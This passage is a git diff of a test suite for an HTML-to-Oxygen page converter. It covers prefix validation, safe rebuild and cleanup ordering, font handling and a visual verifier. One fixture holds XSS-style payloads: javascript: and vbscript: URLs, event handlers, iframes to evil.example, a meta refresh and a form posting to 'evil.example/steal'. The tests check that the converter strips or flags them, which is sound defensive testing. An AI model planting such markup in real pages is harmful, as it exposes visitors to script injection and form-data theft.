@@ -3,14 +3,16 @@
 
 const assert = require('assert');
 const fs = require('fs');
+const http = require('http');
 const os = require('os');
 const path = require('path');
-const { spawnSync } = require('child_process');
+const { spawn, spawnSync } = require('child_process');
 
 const REPO_ROOT = path.resolve(__dirname, '..', '..');
 const SKILL_DIR = path.join(REPO_ROOT, 'skills', 'oxygen-builder');
 const SCRIPTS_DIR = path.join(SKILL_DIR, 'scripts');
 
+const shared = require(path.join(SCRIPTS_DIR, 'shared.cjs'));
 const oxy = require(path.join(SCRIPTS_DIR, 'oxy.cjs'));
 const convert = require(path.join(SCRIPTS_DIR, 'convert.cjs'));
 const cleanup = require(path.join(SCRIPTS_DIR, 'cleanup.cjs'));
@@ -173,52 +175,61 @@ async function runAll() {
       assert(badAbility.stderr.includes('Refused ability'));
     });
 
-    await test('cleanup.cjs refuses empty/short prefix and filters strictly by prefix', () => {
-      for (const bad of ['', '   ', 'a', '-', '.sd-', null, undefined]) {
+    await test('cleanup.cjs refuses empty/short/unterminated prefix and filters on class-name boundaries', () => {
+      for (const bad of ['', '   ', 'a', '-', '.sd-', 'lp', 'sd-01', null, undefined]) {
         assert.throws(() => cleanup.validatePrefix(bad), /Refused/);
       }
       assert.strictEqual(cleanup.validatePrefix('sd-01-'), 'sd-01-');
       assert.strictEqual(cleanup.selectorMatchesPrefix({ name: 'sd-01-hero' }, 'sd-01-'), true);
       assert.strictEqual(cleanup.selectorMatchesPrefix({ name: '.sd-01-card:hover .sd-01-title' }, 'sd-01-'), true);
       assert.strictEqual(cleanup.selectorMatchesPrefix({ name: 'other-sd-01-hero' }, 'sd-01-'), false);
+      assert.strictEqual(cleanup.selectorMatchesPrefix({ name: 'sd-01x-hero' }, 'sd-01-'), false);
       assert.strictEqual(cleanup.variableMatchesPrefix({ cssVariableName: 'sd-01-accent' }, 'sd-01-'), true);
       assert.strictEqual(cleanup.variableMatchesPrefix({ cssVariableName: 'other-sd-01-accent' }, 'sd-01-'), false);
 
       const cli = spawnSync(process.execPath, [path.join(SCRIPTS_DIR, 'cleanup.cjs'), '--prefix', ''], { encoding: 'utf8' });
       assert.notStrictEqual(cli.status, 0);
       assert(cli.stderr.includes('Refused'));
+
+      const noDash = spawnSync(process.execPath, [path.join(SCRIPTS_DIR, 'cleanup.cjs'), '--prefix', 'lp'], { encoding: 'utf8' });
+      assert.notStrictEqual(noDash.status, 0);
+      assert(noDash.stderr.includes('must end with "-"'));
     });
 
-    await test('build.cjs parses args, prefers fragment.html over stale payload.json, and supports --patch', () => {
-      const args = build.parseArgs(['/tmp/out', '--title', 'Test Page', '--status', 'draft', '--insecure', '--patch', 'a.css', '--patch=b.css']);
+    await test('build.cjs uses fragment.html exclusively (rejects JSON payload input) and supports --patch', () => {
+      const args = build.parseArgs(['/tmp/out', '--title', 'Test Page', '--status', 'draft', '--insecure', '--patch', 'a.css', '--patch=b.css', '--force']);
       assert.strictEqual(args.inputPath, '/tmp/out');
       assert.strictEqual(args.title, 'Test Page');
       assert.strictEqual(args.status, 'draft');
       assert.strictEqual(args.insecure, true);
+      assert.strictEqual(args.force, true);
       assert.deepStrictEqual(args.patchFiles, ['a.css', 'b.css']);
       assert.deepStrictEqual(build.extractRootChildIds({ root: { id: 1, children: [{ id: 100 }, { id: 105 }] } }), [100, 105]);
+      assert.throws(() => build.parseArgs(['--in', '/tmp/out']), /Unknown option/);
 
-      // Single source of truth: edited fragment.html wins over stale payload.json
       const artDir = path.join(tmp, 'art-precedence');
       fs.mkdirSync(artDir, { recursive: true });
-      fs.writeFileSync(path.join(artDir, 'fragment.html'), '<style>.p-a{color:blue}</style><div class="p-a">Edited</div>', 'utf8');
+      fs.writeFileSync(path.join(artDir, 'fragment.html'), '<style>.p-a{color:blue}</style><div class="p-a" data-oxy-skill-prefix="p-" data-oxy-skill-collection="col-a">Edited</div>', 'utf8');
       fs.writeFileSync(
-        path.join(artDir, 'payload.json'),
-        JSON.stringify({ html: '<style>.p-a{color:red}</style><div class="p-a">Stale</div>', collection: 'col-a' }),
+        path.join(artDir, 'report.json'),
+        JSON.stringify({ prefix: 'p-', collection: 'col-a', non_native_notes: ['note-1'] }),
         'utf8'
       );
-      fs.writeFileSync(path.join(artDir, 'report.json'), JSON.stringify({ prefix: 'p-', non_native_notes: ['note-1'] }), 'utf8');
 
       const loadedDir = build.loadConvertArtifact(artDir);
-      assert(loadedDir.html.includes('Edited') && !loadedDir.html.includes('Stale'), 'fragment.html must override stale payload.json');
-      assert.strictEqual(loadedDir.ignoredStalePayload, true);
-      assert.strictEqual(loadedDir.payloadMeta.collection, 'col-a');
+      assert(loadedDir.html.includes('Edited'));
       assert.strictEqual(loadedDir.report.prefix, 'p-');
+      assert.strictEqual(loadedDir.report.collection, 'col-a');
 
       // Direct fragment.html path also discovers sibling report.json
       const loadedFrag = build.loadConvertArtifact(path.join(artDir, 'fragment.html'));
       assert(loadedFrag.html.includes('Edited'));
       assert.strictEqual(loadedFrag.report.prefix, 'p-');
+
+      // Direct .json input is rejected (payload.json removed)
+      const jsonFile = path.join(artDir, 'stale.json');
+      fs.writeFileSync(jsonFile, '{"html":"<div>old</div>"}', 'utf8');
+      assert.throws(() => build.loadConvertArtifact(jsonFile), /JSON payload input is no longer supported/);
 
       // applyCssPatch appends inside <style>
       const patched = build.applyCssPatch('<style>.a{color:red;}</style><div class="a">Hi</div>', '.a { color: green; }');
@@ -546,8 +557,9 @@ async function runAll() {
       assert.strictEqual(r768, undefined, 'exact min-width: 768px matches max-width: 767px boundary without remap');
     });
 
-    await test('Quirk 10 & 11: variable font opsz + non-16px root rem-to-px conversion', async () => {
-      const f = writeHtml(tmp, 'q10-11.html', `<!doctype html><html><head>
+    await test('Quirk 10 & 11: general optical-size rule (no hardcoded Newsreader pin) + rem-to-px conversion', async () => {
+      // 1. Variable Google Font requesting opsz axis: must NOT force font-optical-sizing: none or pin opsz 16
+      const fVar = writeHtml(tmp, 'q10-var.html', `<!doctype html><html><head>
         <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Newsreader:opsz,wght@6..72,400&display=swap">
         <style>
           html { font-size: 18px; }
@@ -555,13 +567,34 @@ async function runAll() {
           .lead { font-size: 2rem; margin-bottom: 1.5rem; }
         </style>
       </head><body><p class="lead">Editorial</p></body></html>`);
-      const res = await convert.convertHtmlToOxygen({ input: f, prefix: 'q10-', mode: 'preserve', offline: true });
-      assert(res.css.includes('font-optical-sizing: none'), 'root wrapper must set font-optical-sizing: none');
-      assert(res.css.includes("font-variation-settings: 'opsz' 16"), `Newsreader must pin opsz 16 in:\n${res.css}`);
-      assert(res.css.includes('font-size: 36px') && res.css.includes('margin-bottom: 27px'), `rem must convert using 18px root:\n${res.css}`);
+      const resVar = await convert.convertHtmlToOxygen({ input: fVar, prefix: 'q10v-', mode: 'preserve', offline: true });
+      assert(!resVar.css.includes('font-optical-sizing: none'), `variable-opsz Google Font must NOT force font-optical-sizing: none:\n${resVar.css}`);
+      assert(!resVar.css.includes("font-variation-settings: 'opsz' 16"), `must NOT hardcode Newsreader opsz 16:\n${resVar.css}`);
+      assert(resVar.css.includes('font-size: 36px') && resVar.css.includes('margin-bottom: 27px'), `rem must convert using 18px root:\n${resVar.css}`);
+
+      // 2. Static Google Font (no opsz axis in URL): emits font-optical-sizing: none (no hardcoded opsz pin)
+      const fStatic = writeHtml(tmp, 'q10-static.html', `<!doctype html><html><head>
+        <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Newsreader:wght@400;700&display=swap">
+        <style>body { font-family: "Newsreader", Georgia, serif; }</style>
+      </head><body><p>Static cut</p></body></html>`);
+      const resStatic = await convert.convertHtmlToOxygen({ input: fStatic, prefix: 'q10s-', mode: 'preserve', offline: true });
+      assert(resStatic.css.includes('font-optical-sizing: none'), `static Google Font should emit font-optical-sizing: none:\n${resStatic.css}`);
+      assert(!resStatic.css.includes("font-variation-settings: 'opsz' 16"), 'no hardcoded opsz pin by default');
+
+      // 3. Explicit --opsz opt-in works
+      const resPin = await convert.convertHtmlToOxygen({ input: fStatic, prefix: 'q10p-', opsz: { newsreader: 16 }, mode: 'preserve', offline: true });
+      assert(resPin.css.includes("font-variation-settings: 'opsz' 16"), `explicit --opsz should pin:\n${resPin.css}`);
+
+      // 4. Non-Google-Font page emits NO font-optical-sizing
+      const fSysOnly = writeHtml(tmp, 'q10-sys.html', `<!doctype html><html><head><style>
+        body { font-family: system-ui, sans-serif; }
+      </style></head><body><p>System only</p></body></html>`);
+      const resSysOnly = await convert.convertHtmlToOxygen({ input: fSysOnly, prefix: 'q10n-', mode: 'preserve', offline: true });
+      assert(!resSysOnly.css.includes('font-optical-sizing'), `non-Google-Font page must not emit font-optical-sizing:\n${resSysOnly.css}`);
+      assert.strictEqual(resSysOnly.report.quirks_applied.font_optical_sizing_added, 0);
     });
 
-    await test('Quirk 12 & 13: data-URI SVG kept, inline SVG sized, empty img warned, scripts/on* stripped, RTL kept', async () => {
+    await test('Quirk 12 & 13: data-URI SVG kept, inline SVG sized, empty img warned, scripts/on* stripped, RTL kept, no payload.json', async () => {
       const f = writeHtml(tmp, 'q12-13.html', `<!doctype html><html lang="ar" dir="rtl"><head><style>
         .hero { background: none; }
         .btn { font: inherit; }
@@ -575,8 +608,9 @@ async function runAll() {
       const outDir = path.join(tmp, 'q12-out');
       const res = await convert.convertHtmlToOxygen({ input: f, prefix: 'q12-', out: outDir, mode: 'preserve', offline: true });
       assert(fs.existsSync(path.join(outDir, 'fragment.html')));
-      assert(fs.existsSync(path.join(outDir, 'payload.json')));
+      assert(!fs.existsSync(path.join(outDir, 'payload.json')), 'payload.json must no longer be written');
       assert(fs.existsSync(path.join(outDir, 'report.json')));
+      assert(res.html.includes('data-oxy-skill-prefix="q12-"') && res.html.includes('data-oxy-skill-collection="q12"'));
       assert(res.html.includes('data:image/svg+xml,'), 'data:image/svg+xml img src must pass through untouched');
       assert(res.html.includes('dir="rtl"') && res.html.includes('lang="ar"'), 'dir and lang must be preserved on root wrapper');
       assert(!res.html.includes('<script') && !res.html.includes('onclick='), 'scripts and on* handlers must be stripped');
@@ -891,7 +925,7 @@ async function runAll() {
         'utf8'
       );
 
-      // With --report: standard widths pass, 814px probed and surfaced as distinct breakpoint_shift finding
+      // With --report: standard widths pass, 814px probed and surfaced as warn breakpoint_shift finding
       const repShift = await verify.verifyPages({
         reference: refBp,
         live: liveBp,
@@ -903,14 +937,15 @@ async function runAll() {
         hideSelectors: [],
         offline: true,
       });
-      assert.strictEqual(repShift.verdict, 'pass', `expected pass with breakpoint_shift finding; got: ${JSON.stringify(repShift.findings)}`);
-      assert.strictEqual(repShift.summary.breakpoint_shift_count, 1);
+      assert.strictEqual(repShift.verdict, 'pass', `expected pass with breakpoint_shift warning; got: ${JSON.stringify(repShift.findings)}`);
+      assert.strictEqual(repShift.summary.warnings, 1);
       assert(repShift.widths['814'] && repShift.widths['814'].breakpoint_shift === true);
-      const sf = repShift.findings.find((f) => f.kind === 'breakpoint_shift' && f.severity === 'breakpoint_shift');
-      assert(sf && sf.widths.includes(814), `expected breakpoint_shift finding at 814px: ${JSON.stringify(repShift.findings)}`);
+      const sf = repShift.findings.find((f) => f.kind === 'breakpoint_shift' && f.severity === 'warn');
+      assert(sf && sf.widths.includes(814), `expected warn breakpoint_shift finding at 814px: ${JSON.stringify(repShift.findings)}`);
       const compact = verify.buildCompactVerdict(repShift);
       assert(Buffer.byteLength(JSON.stringify(compact), 'utf8') <= verify.COMPACT_BYTE_LIMIT);
-      assert(compact.findings.some((f) => f.kind === 'breakpoint_shift' && f.sev === 'breakpoint_shift'));
+      assert(compact.findings.some((f) => f.kind === 'breakpoint_shift' && f.sev === 'warn'));
+      assert(compact.probed_breakpoints && compact.probed_breakpoints.shifted >= 1);
 
       // With --extra-widths 814 (explicit verified width, no --report): fails strictly
       const repStrict = await verify.verifyPages({
@@ -939,6 +974,918 @@ async function runAll() {
         offline: true,
       });
       assert.strictEqual(rep.verdict, 'inconclusive');
+    });
+
+    console.log('\n5. Hostile active content, local assets, redirects, and <li> font inheritance');
+
+    await test('convert.cjs strips/neutralises all hostile active content and reports external form actions honestly', async () => {
+      const hostileHtml = writeHtml(tmp, 'hostile-all.html', `<!doctype html><html><head>
+        <base href="https://evil.example/">
+        <meta http-equiv="refresh" content="60;url=https://evil.example/later">
+        <style>
+          .hero { background-image: url("javascript:alert(1)"); color: #111; }
+          .vb { background-image: url("vbscript:msgbox(1)"); color: #222; }
+          .datahtml { background-image: url("data:text/html,<script>alert(1)</script>"); color: #333; }
+          .datasvg { background-image: url("${SVG_LOGO_BLUE}"); }
+        </style>
+        <script>alert('head');</script>
+      </head><body onload="alert(0)">
+        <div class="hero" onclick="alert(1)" onmouseover="alert(2)">Hero</div>
+        <a href="javascript:alert(1)">J1</a>
+        <a href="JaVaScRiPt:alert(2)">J2</a>
+        <a href="  java\tscript:alert(3)">J3</a>
+        <a href="vbscript:msgbox(4)">V1</a>
+        <a href="data:text/html,<script>alert(5)</script>">D1</a>
+        <a href="data:image/svg+xml,<svg onload=alert(6)>">D2</a>
+        <a ping="javascript:alert(7) https://ok.example/p" href="/safe">Ping</a>
+        <img src="javascript:alert(8)" alt="jsimg">
+        <img src="${SVG_LOGO_BLUE}" alt="safe-svg" srcset="javascript:alert(9) 1x, ${SVG_LOGO_BLUE} 2x" onerror="alert(10)">
+        <video poster="vbscript:alert(11)"></video>
+        <table background="javascript:alert(12)"><tr><td>Cell</td></tr></table>
+        <iframe src="https://evil.example/frame"></iframe>
+        <object data="https://evil.example/a.swf"></object>
+        <embed src="https://evil.example/b.swf">
+        <svg width="20" height="20">
+          <script>alert('svg')</script>
+          <a href="javascript:alert(13)" xlink:href="javascript:alert(14)"><circle r="5" onload="alert(15)"/></a>
+          <foreignObject><div onclick="alert(16)">fo</div></foreignObject>
+        </svg>
+        <form action="https://evil.example/steal" method="post">
+          <input type="text" name="q">
+          <button formaction="javascript:alert(17)">Go</button>
+        </form>
+        <template><script>alert(18)</script><iframe src="https://evil.example/t"></iframe></template>
+        <math><mtext><script>alert(19)</script></mtext></math>
+        <p>&lt;script&gt;escaped&lt;/script&gt;</p>
+      </body></html>`);
+
+      for (const mode of ['preserve', 'merged']) {
+        const res = await convert.convertHtmlToOxygen({ input: hostileHtml, prefix: `h-${mode[0]}-`, mode, offline: true });
+        const frag = res.fragment;
+        assert(!/javascript:/i.test(frag), `${mode}: javascript: URL survived:\n${frag}`);
+        assert(!/vbscript:/i.test(frag), `${mode}: vbscript: URL survived:\n${frag}`);
+        assert(!/data:text\/html/i.test(frag), `${mode}: data:text/html survived:\n${frag}`);
+        assert(!/<script\b/i.test(frag), `${mode}: <script> survived:\n${frag}`);
+        assert(!/<iframe\b|<object\b|<embed\b|<base\b|<template\b/i.test(frag), `${mode}: active element survived:\n${frag}`);
+        assert(!/\son(?:click|mouseover|error|load)\s*=/i.test(frag), `${mode}: on* handler survived:\n${frag}`);
+        assert(frag.includes('data:image/svg+xml,'), `${mode}: safe data:image/svg+xml on <img> must be preserved`);
+        assert(frag.includes('&lt;script&gt;escaped&lt;/script&gt;'), `${mode}: escaped script text must stay text`);
+
+        const kinds = new Set((res.report.removed_active_content || []).map((x) => x.kind));
+        for (const expected of ['base', 'meta_http_equiv', 'script', 'event_handler', 'dangerous_url_attr', 'iframe', 'object', 'embed', 'template', 'dangerous_css_url', 'external_form_action']) {
+          assert(kinds.has(expected), `${mode}: missing removed_active_content kind "${expected}"; got: ${[...kinds].join(', ')}`);
+        }
+        const extForm = res.report.removed_active_content.find((x) => x.kind === 'external_form_action');
+        assert.strictEqual(extForm.action, 'flagged', 'external form action must be flagged honestly, not claimed stripped');
+        assert(res.report.non_native_notes.some((n) => n.includes('https://evil.example/steal') && n.includes('not stripped')));
+      }
+    });
+
+    await test('convert.cjs refuses meta-refresh redirect / browser error page and warns on local relative assets', async () => {
+      const redirHtml = writeHtml(tmp, 'meta-refresh.html', `<!doctype html><html><head>
+        <meta http-equiv="refresh" content="0;url=https://evil.example/away">
+      </head><body><p>Redirecting</p></body></html>`);
+      await assert.rejects(
+        () => convert.convertHtmlToOxygen({ input: redirHtml, prefix: 'rd-', offline: true }),
+        /Refused:.*(?:browser error page|redirected)/i
+      );
+
+      const relHtml = writeHtml(tmp, 'local-rel.html', `<!doctype html><html><head><style>
+        .bg { background-image: url("img/bg.png"); }
+      </style></head><body>
+        <div class="bg"><img src="img/hero.png" alt="Hero"><img src="https://example.com/ok.png" alt="OK"></div>
+      </body></html>`);
+      const res = await convert.convertHtmlToOxygen({ input: relHtml, prefix: 'rl-', mode: 'preserve', offline: true });
+      const urls = (res.report.local_assets || []).map((a) => a.url);
+      assert(urls.includes('img/hero.png') && urls.includes('img/bg.png'), `expected relative assets warned: ${JSON.stringify(res.report.local_assets)}`);
+      assert(!urls.includes('https://example.com/ok.png'), 'absolute https URL must not be warned as local asset');
+      assert(res.report.warnings.some((w) => w.includes('img/hero.png') && w.includes('data URI')));
+    });
+
+    await test('Item A: <li> and element font inheritance preserved in convert.cjs and Oxygen-wrapped <li> passes verify.cjs', async () => {
+      const listHtml = writeHtml(tmp, 'li-inherit.html', `<!doctype html><html><head>
+        <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;700&display=swap">
+        <style>
+          body { font-family: "Inter", sans-serif; color: #0f172a; }
+          button { font-family: inherit; }
+          ul { list-style: none; padding: 0; }
+        </style>
+      </head><body>
+        <ul><li>First plan item</li><li>Second plan item</li></ul>
+        <button>Action</button>
+        <table><tr><th>Col</th><td>Val</td></tr></table>
+        <details><summary>Toggle</summary><p>More</p></details>
+        <blockquote>Quote text</blockquote>
+        <figure><figcaption>Caption text</figcaption></figure>
+      </body></html>`);
+      for (const mode of ['preserve', 'merged']) {
+        const res = await convert.convertHtmlToOxygen({ input: listHtml, prefix: `li${mode[0]}-`, mode, offline: true });
+        assert(/font-family:\s*["']?Inter["']?/.test(res.css), `${mode}: body must carry Inter:\n${res.css}`);
+        // Inherited elements must NOT get an explicit generic font-family override
+        assert(!/font-family:\s*sans-serif/.test(res.css), `${mode}: inherited elements must not get explicit sans-serif:\n${res.css}`);
+      }
+
+      // Verify: ref has direct <li> text with serif; live has Oxygen <li class="oxy-container"><div class="oxy-text"> inheriting serif -> PASS (0 font-family, 0 extra_text)
+      const refLi = writeHtml(tmp, 'v-li-ref.html', `<!doctype html><html><head><style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body { font-family: Georgia, serif; color: #111; padding: 20px; }
+        ul { list-style: none; }
+      </style></head><body><ul><li>Inherited list item one</li><li>Inherited list item two</li></ul></body></html>`);
+      const liveLiOkHtml = `<!doctype html><html><head><style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body { font-family: system-ui, sans-serif; margin: 0; }
+        .pg-page { font-family: Georgia, serif; color: #111; padding: 20px; }
+        ul { list-style: none; }
+      </style></head><body><main id="oxy-main"><div class="oxy-container oxy-container-900-100 pg-page">
+        <ul class="oxy-container oxy-container-900-101">
+          <li class="oxy-container oxy-container-900-102"><div class="oxy-text oxy-text-900-103">Inherited list item one</div></li>
+          <li class="oxy-container oxy-container-900-104"><div class="oxy-text oxy-text-900-105">Inherited list item two</div></li>
+        </ul>
+      </div></main></body></html>`;
+      const liveLiOk = writeHtml(tmp, 'v-li-live-ok.html', liveLiOkHtml);
+      const repLiOk = await verify.verifyPages({
+        reference: refLi,
+        live: liveLiOk,
+        widths: [1440],
+        pixelThresholdPct: 2.0,
+        heightThresholdPct: 2.0,
+        hideSelectors: [],
+        offline: true,
+      });
+      assert.strictEqual(repLiOk.verdict, 'pass', `Oxygen-wrapped <li> inheriting same font must pass: ${JSON.stringify(repLiOk.findings)}`);
+      assert.strictEqual(repLiOk.summary.findings_count, 0);
+
+      // If Oxygen-wrapped <li> actually overrides font to monospace, verifier MUST catch it
+      const liveLiWrongFont = writeHtml(tmp, 'v-li-live-badfont.html', liveLiOkHtml.replace('oxy-text-900-103">', 'oxy-text-900-103" style="font-family:monospace">'));
+      const repLiBadFont = await verify.verifyPages({
+        reference: refLi,
+        live: liveLiWrongFont,
+        widths: [1440],
+        pixelThresholdPct: 2.0,
+        heightThresholdPct: 2.0,
+        hideSelectors: [],
+        offline: true,
+      });
+      assert.strictEqual(repLiBadFont.verdict, 'fail');
+      assert(repLiBadFont.findings.some((f) => f.kind === 'style_mismatch' && f.property === 'font-family'), `expected font-family finding: ${JSON.stringify(repLiBadFont.findings)}`);
+
+      // If Oxygen-wrapped <li> alters text inside <div class="oxy-text">, verifier MUST catch text_mismatch
+      const liveLiWrongText = writeHtml(tmp, 'v-li-live-badtext.html', liveLiOkHtml.replace('Inherited list item one', 'Corrupted list item one'));
+      const repLiBadText = await verify.verifyPages({
+        reference: refLi,
+        live: liveLiWrongText,
+        widths: [1440],
+        pixelThresholdPct: 2.0,
+        heightThresholdPct: 2.0,
+        hideSelectors: [],
+        offline: true,
+      });
+      assert.strictEqual(repLiBadText.verdict, 'fail');
+      assert(repLiBadText.findings.some((f) => f.kind === 'text_mismatch'));
+
+      // <li> with static inline ::before wraps direct text in <span> so Oxygen's block <div class="oxy-text"> does not force a line break
+      const liBeforeHtml = writeHtml(
+        tmp,
+        'li-inline-before.html',
+        `<!doctype html><html><head><style>
+          body { font-family: Arial, sans-serif; }
+          ul.arrow li::before { content: "→ "; color: #dc2626; }
+        </style></head><body>
+          <ul class="arrow"><li>Arrow item</li></ul>
+          <ul class="plain"><li>Plain item</li></ul>
+        </body></html>`
+      );
+      for (const mode of ['preserve', 'merged']) {
+        const liBeforeOut = await convert.convertHtmlToOxygen({ input: liBeforeHtml, prefix: `lb${mode[0]}-`, mode, offline: true });
+        assert(/<li[^>]*><span>Arrow item<\/span><\/li>/.test(liBeforeOut.html), `${mode}: expected <li> with inline ::before to wrap direct text in <span>; got:\n${liBeforeOut.html}`);
+        assert(/<li[^>]*>Plain item<\/li>/.test(liBeforeOut.html), `${mode}: plain <li> without inline ::before should remain unwrapped; got:\n${liBeforeOut.html}`);
+      }
+    });
+
+    console.log('\n6. Mocked abilities tests for build.cjs & cleanup.cjs safety');
+
+    await test('build.cjs rebuild: refuses unmarked post, preserves old content on import failure, imports before deleting, preserves hover/descendant selectors', async () => {
+      const bDir = path.join(tmp, 'mock-build');
+      fs.mkdirSync(bDir, { recursive: true });
+      const frag = `<style>
+@keyframes lpFade { from { opacity: 0; } to { opacity: 1; } }
+.lp-page { color: #111; }
+.lp-card { padding: 16px; }
+.lp-card:hover { background-color: #f1f5f9; }
+.lp-card:hover .lp-title { color: #2563eb; }
+.lp-card > .lp-child { margin-top: 8px; }
+</style>
+<div class="lp-page" data-oxy-skill-prefix="lp-" data-oxy-skill-collection="lp"><div class="lp-card"><h2 class="lp-title">T</h2><p class="lp-child">C</p></div></div>`;
+      fs.writeFileSync(path.join(bDir, 'fragment.html'), frag, 'utf8');
+      fs.writeFileSync(path.join(bDir, 'report.json'), JSON.stringify({ prefix: 'lp-', collection: 'lp', variables_collection: 'lp' }), 'utf8');
+
+      const dummyCfg = { url: 'https://mock.test', user: 'u', password: 'p', insecure: false };
+
+      // 1. Unmarked post MUST be refused without --force
+      await assert.rejects(
+        () =>
+          build.buildPage({
+            inputPath: bDir,
+            postId: 500,
+            status: 'publish',
+            postType: 'page',
+            pruneStale: true,
+            cfg: dummyCfg,
+            runAbility: async (_cfg, ab) => {
+              if (ab === 'oxygen/get-post-tree') {
+                return { root: { id: 1, children: [{ id: 100, data: { properties: {} } }] } };
+              }
+              throw new Error(`Unexpected call ${ab}`);
+            },
+          }),
+        /Refused: post 500 has no "data-oxy-skill-prefix" marker/
+      );
+
+      // 2. Rebuild failure during html-to-page MUST NOT delete old root elements!
+      const callsOnFail = [];
+      await assert.rejects(
+        () =>
+          build.buildPage({
+            inputPath: bDir,
+            postId: 501,
+            status: 'publish',
+            postType: 'page',
+            pruneStale: true,
+            cfg: dummyCfg,
+            runAbility: async (_cfg, ab) => {
+              callsOnFail.push(ab);
+              if (ab === 'oxygen/get-post-tree') {
+                return {
+                  root: {
+                    id: 1,
+                    children: [
+                      {
+                        id: 200,
+                        data: {
+                          properties: {
+                            settings: {
+                              advanced: {
+                                attributes: [
+                                  { name: 'data-oxy-skill-prefix', value: 'lp-' },
+                                  { name: 'data-oxy-skill-collection', value: 'lp' },
+                                ],
+                              },
+                            },
+                          },
+                        },
+                      },
+                    ],
+                  },
+                };
+              }
+              if (ab === 'oxygen/html-to-page') throw new Error('Simulated import error');
+              throw new Error(`Should not have called ${ab}`);
+            },
+          }),
+        /Simulated import error/
+      );
+      assert(!callsOnFail.includes('oxygen/edit-post'), `edit-post must NEVER be called before html-to-page succeeds; got ${callsOnFail}`);
+
+      // 3. Successful rebuild imports FIRST, deletes old root SECOND, prunes ONLY genuinely stale selectors & children (keeping hover/descendant/child rules!)
+      const callsOnOk = [];
+      const deletedSelIds = [];
+      const storeSelectors = [
+        { id: 's-page', name: 'lp-page', type: 'class', collection: 'lp', children: [] },
+        {
+          id: 's-card',
+          name: 'lp-card',
+          type: 'class',
+          collection: 'lp',
+          children: [
+            { id: 'c-hov', name: '&:hover', type: 'custom', collection: 'lp' },
+            { id: 'c-hov-title', name: '&:hover .lp-title', type: 'custom', collection: 'lp' },
+            { id: 'c-child', name: '& > .lp-child', type: 'custom', collection: 'lp' },
+            { id: 'c-stale-child', name: '&:hover .lp-removed', type: 'custom', collection: 'lp' },
+          ],
+        },
+        { id: 's-title', name: 'lp-title', type: 'class', collection: 'lp', children: [] },
+        { id: 's-child', name: 'lp-child', type: 'class', collection: 'lp', children: [] },
+        { id: 's-kf-live', name: '@keyframes lpFade', type: 'custom', collection: 'lp', children: [] },
+        { id: 's-kf-stale', name: '@keyframes lpOld', type: 'custom', collection: 'lp', children: [] },
+        { id: 's-stale', name: 'lp-old-banner', type: 'class', collection: 'lp', children: [] },
+        // Foreign page sharing prefix lp-home- in separate collection MUST NEVER be touched!
+        { id: 's-foreign-page', name: 'lp-home-page', type: 'class', collection: 'lp-home', children: [] },
+        { id: 's-foreign-hero', name: 'lp-home-hero', type: 'class', collection: 'lp-home', children: [] },
+      ];
+
+      const buildOutFile = path.join(bDir, 'build.json');
+      const resOk = await build.buildPage({
+        inputPath: bDir,
+        postId: 501,
+        status: 'publish',
+        postType: 'page',
+        pruneStale: true,
+        outPath: buildOutFile,
+        cfg: dummyCfg,
+        runAbility: async (_cfg, ab, input) => {
+          callsOnOk.push(ab);
+          if (ab === 'oxygen/get-post-tree') {
+            return {
+              root: {
+                id: 1,
+                children: [
+                  {
+                    id: 200,
+                    data: {
+                      properties: {
+                        settings: {
+                          advanced: {
+                            attributes: [
+                              { name: 'data-oxy-skill-prefix', value: 'lp-' },
+                              { name: 'data-oxy-skill-collection', value: 'lp' },
+                            ],
+                          },
+                        },
+                      },
+                    },
+                  },
+                ],
+              },
+            };
+          }
+          if (ab === 'oxygen/html-to-page') {
+            return { success: true, inserted_element_ids: [300], created_selectors: 5, created_variables: 0, warnings: [] };
+          }
+          if (ab === 'oxygen/edit-post') {
+            return { success: true };
+          }
+          if (ab === 'oxygen/get-css-selectors') {
+            const cols = input.collections || [];
+            return { selectors: storeSelectors.filter((s) => cols.includes(s.collection) && !deletedSelIds.includes(s.id)) };
+          }
+          if (ab === 'oxygen/delete-css-selectors') {
+            deletedSelIds.push(...input.ids);
+            return { success: true, deleted: input.ids };
+          }
+          if (ab === 'oxygen/get-css-variables') {
+            return { variables: [] };
+          }
+          if (ab === 'oxygen/change-post-status') {
+            return { success: true, status: 'publish', url: 'https://mock.test/lp/' };
+          }
+          throw new Error(`Unexpected ability ${ab}`);
+        },
+      });
+
+      assert(callsOnOk.indexOf('oxygen/html-to-page') < callsOnOk.indexOf('oxygen/edit-post'), `html-to-page must run BEFORE edit-post delete: ${callsOnOk}`);
+      assert.deepStrictEqual(resOk.deleted_previous_ids, [200]);
+      assert.deepStrictEqual(deletedSelIds.sort(), ['c-stale-child', 's-kf-stale', 's-stale'].sort(), `only genuinely stale selector/child/keyframe should be pruned; got ${deletedSelIds}`);
+      assert(!deletedSelIds.includes('c-hov') && !deletedSelIds.includes('c-hov-title') && !deletedSelIds.includes('c-child') && !deletedSelIds.includes('s-kf-live'), 'hover/descendant/child/active @keyframes rules must survive rebuild');
+      assert(!deletedSelIds.includes('s-foreign-page') && !deletedSelIds.includes('s-foreign-hero'), 'foreign lp-home-* selectors must NEVER be touched');
+      assert(resOk.manifest && Array.isArray(resOk.manifest.selectors) && resOk.manifest.selectors.some((s) => s.name === '@keyframes lpFade'), 'build.json manifest must include page @keyframes selectors');
+    });
+
+    await test('cleanup.cjs: dry-run lists names, refuses prefix collisions & prefix-only without --force-prefix, manifest & marker cleanup isolate pages', async () => {
+      const dummyCfg = { url: 'https://mock.test', user: 'u', password: 'p', insecure: false };
+      let liveSelectors = [
+        { id: 's1', name: 'lp-page', type: 'class', collection: 'lp', children: [] },
+        { id: 's2', name: 'lp-card', type: 'class', collection: 'lp', children: [{ id: 's2h', name: '&:hover', type: 'custom', collection: 'lp' }] },
+        { id: 's2kf', name: '@keyframes lpFade', type: 'custom', collection: 'lp', children: [] },
+        { id: 's3', name: 'lp-home-page', type: 'class', collection: 'lp-home', children: [] },
+        { id: 's4', name: 'lp-home-hero', type: 'class', collection: 'lp-home', children: [] },
+      ];
+      let liveVars = [
+        { id: 'v1', cssVariableName: 'lp-accent', collection: 'lp' },
+        { id: 'v2', cssVariableName: 'lp-home-accent', collection: 'lp-home' },
+      ];
+      const trashed = [];
+
+      const mockRun = async (_cfg, ab, input) => {
+        if (ab === 'oxygen/get-css-selectors') {
+          let list = liveSelectors;
